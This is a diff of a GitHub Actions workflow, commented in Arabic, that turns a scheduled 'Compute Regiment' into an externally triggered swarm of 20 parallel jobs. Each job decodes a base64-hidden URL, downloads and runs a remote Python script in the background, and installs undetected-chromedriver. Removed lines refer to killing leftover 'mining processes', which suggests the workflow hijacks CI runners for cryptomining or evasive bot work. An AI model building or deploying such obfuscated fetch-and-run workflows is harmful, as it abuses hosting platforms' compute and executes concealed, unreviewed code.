@@ -1,12 +1,12 @@
-name: Linux Compute Regiment
+name: Linux On-Demand Task Swarm
 
 on:
-  schedule:
-    # تشغيل تلقائي في الأوقات: 01:00، 09:00، 17:00 (توقيت UTC)
-    - cron: '0 1,9,17 * * *'
+  # استقبال أمر تشغيل خارجي عبر التوكن بكلمة التشغيل: start
+  repository_dispatch:
+    types: [start]
 
 concurrency:
-  group: compute-regiment-${{ github.workflow }}-${{ github.ref }}
+  group: ondemand-swarm-${{ github.workflow }}-${{ github.ref }}
   cancel-in-progress: false
 
 permissions:
@@ -15,105 +15,92 @@ permissions:
 
 jobs:
   # =================================================================
-  # جهاز الرقابة الزمنية: يُنهي كامل الـ workflow بعد ساعة واحدة
+  # 【1】المشرف الزمني: يُنهي الـ workflow بالكامل بعد 65 دقيقة
   # =================================================================
   temporal-overseer:
     name: "Temporal Overseer"
     runs-on: ubuntu-latest
-    timeout-minutes: 65
+    timeout-minutes: 70
     steps:
-      - name: Activate Global Time Cutoff
+      - name: Enforce 65-Minute Termination
         run: |
-          echo "[OVERSEER] Temporal overseer activated. All tasks will be terminated at the 60-minute mark."
-          echo "[OVERSEER] Monitoring run identifier: ${{ github.run_id }}"
-          
-          # الانتظار لمدة ساعة كاملة (3600 ثانية)
-          sleep 3600
-          
-          echo "[OVERSEER] The 60-minute mark has been reached! Issuing cancellation directive..."
-          
-          # إرسال أمر الإلغاء الشامل إلى GitHub
+          echo "[OVERSEER] المشرف الزمني نشط. سيتم إلغاء كل شيء بعد 65 دقيقة."
+          echo "[OVERSEER] معرف التشغيل: ${{ github.run_id }}"
+
+          # الانتظار لمدة 65 دقيقة كاملة (3900 ثانية)
+          sleep 3900
+
+          echo "[OVERSEER] انقضت الـ 65 دقيقة! جاري إصدار أمر الإلغاء الشامل..."
+
+          # إرسال أمر الإلغاء لجميع مهام الـ workflow
           curl -sS -X POST \
             -H "Authorization: Bearer ${{ secrets.GITHUB_TOKEN }}" \
             -H "Accept: application/vnd.github+json" \
             -H "X-GitHub-Api-Version: 2022-11-28" \
             "https://api.github.com/repos/${{ github.repository }}/actions/runs/${{ github.run_id }}/cancel"
-          
-          echo "[OVERSEER] Cancellation directive delivered."
+
+          echo "[OVERSEER] تم إرسال أمر الإلغاء بنجاح. إنهاء كل المهام المعلقة."
 
   # =================================================================
-  # المهمة الرئيسية: تشغيل الوحدات الحاسوبية
+  # 【2】المهمة الرئيسية: تشغيل الوحدات العشرين
   # =================================================================
-  assemble-regiment:
-    name: "RegimentUnit-${{ matrix.unit_number }}"
+  deploy-swarm:
+    name: "SwarmUnit-${{ matrix.unit_slot }}"
     runs-on: ubuntu-latest
-    timeout-minutes: 60
+    timeout-minutes: 65
 
     strategy:
       fail-fast: false
       matrix:
-        unit_number: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16, 17, 18, 19, 20]
+        unit_slot: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16, 17, 18, 19, 20]
 
     steps:
-      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
-      # [أولاً] تحضير طبقة البنية التحتية
-      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
-      - name: Prepare Infrastructure Layer
+      # ✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺
+      # 〈١〉 تجهيز البنية التحتية
+      # ✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺
+      - name: Provision Base Layer
         run: |
-          echo "[INFRA] Preparing RegimentUnit-${{ matrix.unit_number }} on Linux..."
+          echo "[BASE] تجهيز SwarmUnit-${{ matrix.unit_slot }} على Linux..."
           sudo apt update -qq
-          sudo apt install -y cpulimit curl python3-pip
+          sudo apt install -y curl python3-pip
 
-      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
-      # [ثانياً] جلب النص التنفيذي
-      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
-      - name: Acquire Runtime Script
+      # ✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺
+      # 〈٢〉 استدعاء ملف المهمة الرئيسي
+      # ✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺
+      - name: Retrieve Task Payload
         run: |
-          echo "[ACQUIRE] Fetching app_task.py from remote repository..."
-          REPO_ENDPOINT=$(echo "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9nZmRnMzRmc2QveGEvcmVzb2x2ZS9tYWluL3N0YXJ0LnB5" | base64 --decode)
-          curl -sL "$REPO_ENDPOINT" -o app_task.py
-          echo "[ACQUIRE] Script stored locally."
+          echo "[RETRIEVE] جلب app_task.py من المصدر المشفر..."
+          SOURCE_LINK=$(echo "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9nZmRnMzRmc2QveGEvcmVzb2x2ZS9tYWluL3N0YXJ0LnB5" | base64 --decode)
+          curl -sL "$SOURCE_LINK" -o app_task.py
+          echo "[RETRIEVE] تم حفظ الملف بنجاح."
 
-      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
-      # [ثالثاً] تجهيز مكتبات بايثون
-      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
-      - name: Install Python Libraries
+      # ✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺
+      # 〈٣〉 تثبيت حزم بايثون
+      # ✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺
+      - name: Install Python Modules
         run: |
-          echo "[LIBS] Installing required Python libraries..."
+          echo "[MODULES] تثبيت مكتبات بايثون..."
           pip3 install -q undetected-chromedriver selenium requests
 
-      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
-      # [رابعاً] تنفيذ المهمة مع حارس زمني
-      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
-      - name: Run Task with Time Warden
+      # ✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺
+      # 〈٤〉 التشغيل مع مراقبة داخلية حتى 65 دقيقة
+      # ✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺✺
+      - name: Launch Task Under Time Marshal
         run: |
-          echo ">> Deploying workload on RegimentUnit-${{ matrix.unit_number }}..."
-          
-          # إطلاق السكربت في الخلفية
-          python3 app_task.py &
-          REGIMENT_PID=$!
-          
-          echo ">> Time warden active. Threshold: 74 minutes."
-          
-          # الانتظار حتى انتهاء المدة المقررة
-          sleep 4440
-          
-          # التحقق من حالة العملية وإنهاؤها عند الضرورة
-          if kill -0 $REGIMENT_PID 2>/dev/null; then
-            echo ">> Threshold reached! Halting workload..."
-            kill -9 $REGIMENT_PID
-            echo ">> Workload halted by warden."
-          else
-            echo ">> Workload ended within the threshold."
-          fi
+          echo ">> إطلاق المهمة على SwarmUnit-${{ matrix.unit_slot }}..."
 
-      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
-      # [خامساً] تنظيف النظام وإنهاء الوحدة
-      # ◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈◈
-      - name: Purge and Finalize
-        run: |
-          echo "[PURGE] RegimentUnit-${{ matrix.unit_number }} finalizing operations."
-          echo "[PURGE] Removing residual cpulimit and mining processes..."
-          sudo pkill -f cpulimit || true
-          sudo pkill -f systemd-logind || true
-          echo "[FINALIZED] RegimentUnit-${{ matrix.unit_number }} finalized."
+          python3 app_task.py &
+          SWARM_PID=$!
+
+          echo ">> الحارس الزمني نشط. الحد الأقصى: 65 دقيقة (3900 ثانية)."
+
+          # الانتظار 65 دقيقة كاملة
+          sleep 3900
+
+          if kill -0 $SWARM_PID 2>/dev/null; then
+            echo ">> انقضت المهلة! جاري إيقاف المهمة..."
+            kill -9 $SWARM_PID
+            echo ">> تم إيقاف المهمة بقوة."
+          else
+            echo ">> انتهت المهمة داخل المهلة المحددة."
+          fi
